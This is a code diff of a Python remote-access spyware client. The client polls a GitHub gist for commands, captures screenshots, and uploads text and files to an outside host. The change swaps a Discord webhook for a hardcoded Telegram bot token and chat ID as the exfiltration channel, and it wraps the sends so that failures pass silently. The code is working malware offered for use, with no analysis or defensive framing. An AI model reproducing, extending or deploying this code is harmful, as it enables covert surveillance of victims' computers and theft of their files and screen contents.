@@ -1,7 +1,8 @@
 import os, time, subprocess, tempfile, requests
 from PIL import ImageGrab
 
-WEBHOOK = "https://discord.com/api/webhooks/1578538335889133711/POlbmIptEA2ykMST3biL_e_8VHINrPcbCJbWfmeDkcYnEy3p8-xhnhY7YsL9wUPOrdfp"
+TOKEN = "9139137219:AAGbYoH048TAS7kdwTBnDaOSGBJFXjGQkow"
+CHAT_ID = "6967502281"
 CMD_URL = "https://gist.githubusercontent.com/koko12345ykt-commits/b1078477e65f429bfd71d9ff9cd10a1d/raw/0c0da68d98c220ab26679e65f51e9167e781ca97/cmd.txt"
 CLIENT_TAG = "PC-01"
 POLL_SEC = 5
@@ -9,12 +10,20 @@ POLL_SEC = 5
 _last_cmd = ""
 
 def send_text(text):
-    requests.post(WEBHOOK, json={"content": f"[{CLIENT_TAG}] {text[:1900]}"}, timeout=15)
+    try:
+        requests.post(f"https://api.telegram.org/bot{TOKEN}/sendMessage", 
+                      json={"chat_id": CHAT_ID, "text": f"[{CLIENT_TAG}] {text[:4000]}"}, timeout=15)
+    except Exception:
+        pass
 
 def send_file(path, name=None):
     name = name or path.split("\\")[-1]
-    with open(path, "rb") as f:
-        requests.post(WEBHOOK, files={"file": (name, f)}, timeout=60)
+    try:
+        with open(path, "rb") as f:
+            requests.post(f"https://api.telegram.org/bot{TOKEN}/sendDocument", 
+                          data={"chat_id": CHAT_ID}, files={"document": (name, f)}, timeout=60)
+    except Exception:
+        pass
 
 def grab_screen():
     path = os.path.join(tempfile.gettempdir(), "_s.png")
